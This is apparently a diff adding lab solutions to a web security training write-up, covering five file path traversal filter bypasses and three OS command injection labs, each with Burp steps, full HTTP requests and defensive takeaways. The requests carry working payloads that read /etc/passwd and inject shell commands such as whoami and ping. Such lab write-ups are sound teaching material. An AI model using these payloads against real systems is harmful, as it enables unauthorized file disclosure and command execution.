@@ -250,3 +250,226 @@ Cookie: session=abc123
 4. Inspect the response body in Repeater to confirm the contents of `/etc/passwd` are returned, completing the lab.
 
 > **Key Takeaway:** Passing unvalidated user input into filesystem operations allows callers to escape the intended base directory and read sensitive files. Defensively, validate input against a strict allowlist and canonicalize the resolved path to verify it remains inside the expected base directory.
+
+---
+
+### [PS-PT-02] File path traversal, traversal sequences stripped non-recursively
+
+**Scenario:** The image endpoint (`GET /image?filename=<file>`) strips `../` sequences once without re-applying the filter, letting nested sequences form valid traversal paths after removal and read `/etc/passwd`.
+
+**Solution:**
+
+1. Locate a `GET /image?filename=...` request in Burp **Proxy > HTTP history** and send it to Repeater.
+2. Set `filename` to nested traversal sequences (`....//....//....//etc/passwd`) and send the request:
+
+```http
+GET /image?filename=....//....//....//etc/passwd HTTP/1.1
+Host: target.web-security-academy.net
+Cookie: session=abc123
+
+
+
+```
+
+3. Observe how single-pass removal of `../` leaves a valid traversal path to `/etc/passwd`:
+
+```text
+/var/www/images/....//....//....//etc/passwd -> /etc/passwd
+
+```
+
+4. Check the Repeater response body to verify `/etc/passwd` is returned.
+
+> **Key Takeaway:** Single-pass string stripping fails when nested sequences reform valid traversal paths after removal. Canonicalize paths after decoding and confirm the resolved path stays inside the allowed directory.
+
+---
+
+### [PS-PT-03] File path traversal, traversal sequences stripped with superfluous URL-decode
+
+**Scenario:** The image endpoint (`GET /image?filename=<file>`) blocks traversal sequences in the input and then performs an extra URL-decode before accessing the file on disk. Double-encoding the slash (`%252f`) lets the value bypass the filter check and decode into a traversal path during subsequent decoding to read `/etc/passwd`.
+
+**Solution:**
+
+1. Locate a `GET /image?filename=...` request in Burp **Proxy > HTTP history** and send it to Repeater.
+2. Set `filename` to `..%252f..%252f..%252fetc/passwd` and send the request:
+
+```http
+GET /image?filename=..%252f..%252f..%252fetc/passwd HTTP/1.1
+Host: target.web-security-academy.net
+Cookie: session=abc123
+
+
+
+```
+
+3. Observe how decoding resolves the double-encoded slashes into directory traversal before file access:
+
+```text
+/var/www/images/..%252f..%252f..%252fetc/passwd -> /etc/passwd
+
+```
+
+4. Inspect the Repeater response body to confirm `/etc/passwd` is returned.
+
+> **Key Takeaway:** Validating input before an extra decoding pass allows encoded characters to evade checks and resolve into traversal sequences afterward. Normalize and canonicalize paths after decoding, enforce an allowlist, and verify the resolved path remains inside the base directory.
+
+---
+
+### [PS-PT-04] File path traversal, validation of start of path
+
+**Scenario:** The image endpoint (`GET /image?filename=<file>`) checks that the supplied `filename` begins with an expected base folder path (`/var/www/images`) before reading the file from disk, without preventing directory traversal inside the value. Prepending `/var/www/images/` followed by `../` sequences satisfies the prefix check while traversing up to `/etc/passwd`.
+
+**Solution:**
+
+1. Locate a `GET /image?filename=...` request in Burp **Proxy > HTTP history** and send it to Repeater.
+2. Set `filename` to `/var/www/images/../../../etc/passwd` and send the request:
+
+```http
+GET /image?filename=/var/www/images/../../../etc/passwd HTTP/1.1
+Host: target.web-security-academy.net
+Cookie: session=abc123
+
+
+
+```
+
+3. Observe how the prefix check passes while path resolution steps out to `/etc/passwd`:
+
+```text
+/var/www/images/../../../etc/passwd -> /etc/passwd
+
+```
+
+4. Check the Repeater response body to verify `/etc/passwd` is returned.
+
+> **Key Takeaway:** Checking only the start of a path does not prevent escaping a directory when `../` segments remain allowed. Canonicalize the full resolved path and verify it starts with the intended base directory after normalization.
+
+---
+
+### [PS-PT-05] File path traversal, validation of file extension with null byte bypass
+
+**Scenario:** The image endpoint (`GET /image?filename=<file>`) requires the supplied filename to end with an expected image extension (such as `.png` or `.jpg`), but passes the path to a lower-level file API where a null byte (`%00`) terminates the string early. Appending `%00.png` after `../../../etc/passwd` satisfies the extension check while truncating the filename to `/etc/passwd` when opened on disk.
+
+**Solution:**
+
+1. Locate a `GET /image?filename=...` request in Burp **Proxy > HTTP history** and send it to Repeater.
+2. Set `filename` to `../../../etc/passwd%00.png` and send the request:
+
+```http
+GET /image?filename=../../../etc/passwd%00.png HTTP/1.1
+Host: target.web-security-academy.net
+Cookie: session=abc123
+
+
+
+```
+
+3. Observe how the extension check sees `.png` while null-byte truncation opens `/etc/passwd`:
+
+```text
+/var/www/images/../../../etc/passwd%00.png -> /etc/passwd
+
+```
+
+4. Check the Repeater response body to verify `/etc/passwd` is returned.
+
+> **Key Takeaway:** Suffix checks on strings containing null bytes fail when underlying APIs treat `%00` as a string terminator. Validate filenames against a strict allowlist, reject null bytes, and canonicalize paths before file access.
+
+---
+
+### [PS-CMDi-01] OS command injection, simple case
+
+**Scenario:** The product stock checker passes `productId` and `storeId` into a shell command without sanitization and returns raw command output in the response.
+
+**Solution:**
+
+1. Click **Check stock** on a product page and send the `POST /product/stock` request from Burp **Proxy > HTTP history** to Repeater.
+2. Set `storeId` to `1|whoami` (a shell pipe chaining an inspection command) and send the request:
+
+```http
+POST /product/stock HTTP/1.1
+Host: target.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+
+productId=1&storeId=1|whoami
+
+```
+
+3. Observe how the shell executes the chained command after the stock lookup:
+
+```text
+stockreport.pl 1 1|whoami
+
+```
+
+4. Check the Repeater response body to read the current OS username and solve the lab.
+
+> **Key Takeaway:** Passing unvalidated input into OS shells allows arbitrary command execution. Avoid shell invocation when possible, and enforce strict allowlists or safe APIs when executing system tasks.
+
+---
+
+### [PS-CMDi-02] Blind OS command injection with time delays
+
+**Scenario:** The feedback submission feature passes user-supplied fields (`name`, `email`, `subject`, `message`) into an OS shell command without returning command output in the HTTP response. Injecting a time-delay command into a parameter causes a measurable response delay that confirms blind OS command execution.
+
+**Solution:**
+
+1. Submit a test message on the feedback form and send the captured `POST /feedback/submit` request from Burp **Proxy > HTTP history** to Repeater.
+2. Inject a shell separator and a 10-second sleep command into the `email` parameter (`& ping -c 10 127.0.0.1 &` or URL-encoded `&+ping+-c+10+127.0.0.1+&`) and send the request:
+
+```http
+POST /feedback/submit HTTP/1.1
+Host: target.web-security-academy.net
+Cookie: session=abc123
+Content-Type: application/x-www-form-urlencoded
+
+csrf=test-token&name=test&email=test%40example.com+%26+ping+-c+10+127.0.0.1+%26&subject=test&message=test
+
+```
+
+3. Observe how the shell executes the injected delay command in the background alongside the feedback handler:
+
+```text
+... email test@example.com & ping -c 10 127.0.0.1 & ...
+
+```
+
+4. Check the Repeater response timer to confirm an approximate 10-second delay, completing the lab.
+
+> **Key Takeaway:** Blind OS command injection can be inferred from response timing even when output is suppressed. Avoid shell execution with untrusted input and use parameterized system APIs with strict input validation.
+
+---
+
+### [PS-CMDi-03] Blind OS command injection with output redirection
+
+**Scenario:** The feedback submission feature passes user input into a shell command without returning output directly in the response, while the web-accessible `/var/www/images/` directory is writable and serves product catalog images. Redirecting command output into a file inside `/var/www/images/` lets you retrieve the result via the image loading endpoint.
+
+**Solution:**
+
+1. Submit a test feedback entry and send the captured `POST /feedback/submit` request from Burp **Proxy > HTTP history** to Repeater.
+2. Modify the `email` parameter to redirect command output into `/var/www/images/output.txt` (`||whoami>/var/www/images/output.txt||`) and send the request:
+
+```http
+POST /feedback/submit HTTP/1.1
+Host: target.web-security-academy.net
+Cookie: session=abc123
+Content-Type: application/x-www-form-urlencoded
+
+csrf=test-token&name=test&email=||whoami>/var/www/images/output.txt||&subject=test&message=test
+
+```
+
+3. Locate a product image request (`GET /image?filename=...`) in Repeater or HTTP history, set `filename` to `output.txt`, and send the request:
+
+```http
+GET /image?filename=output.txt HTTP/1.1
+Host: target.web-security-academy.net
+Cookie: session=abc123
+
+
+
+```
+
+4. Inspect the response body to read the output of the command and complete the lab.
+
+> **Key Takeaway:** Blind command execution can be exfiltrated through writable web-accessible directories when direct command output is suppressed. Avoid shell invocation with untrusted input, enforce strict allowlists, and restrict write permissions inside web-served directories.
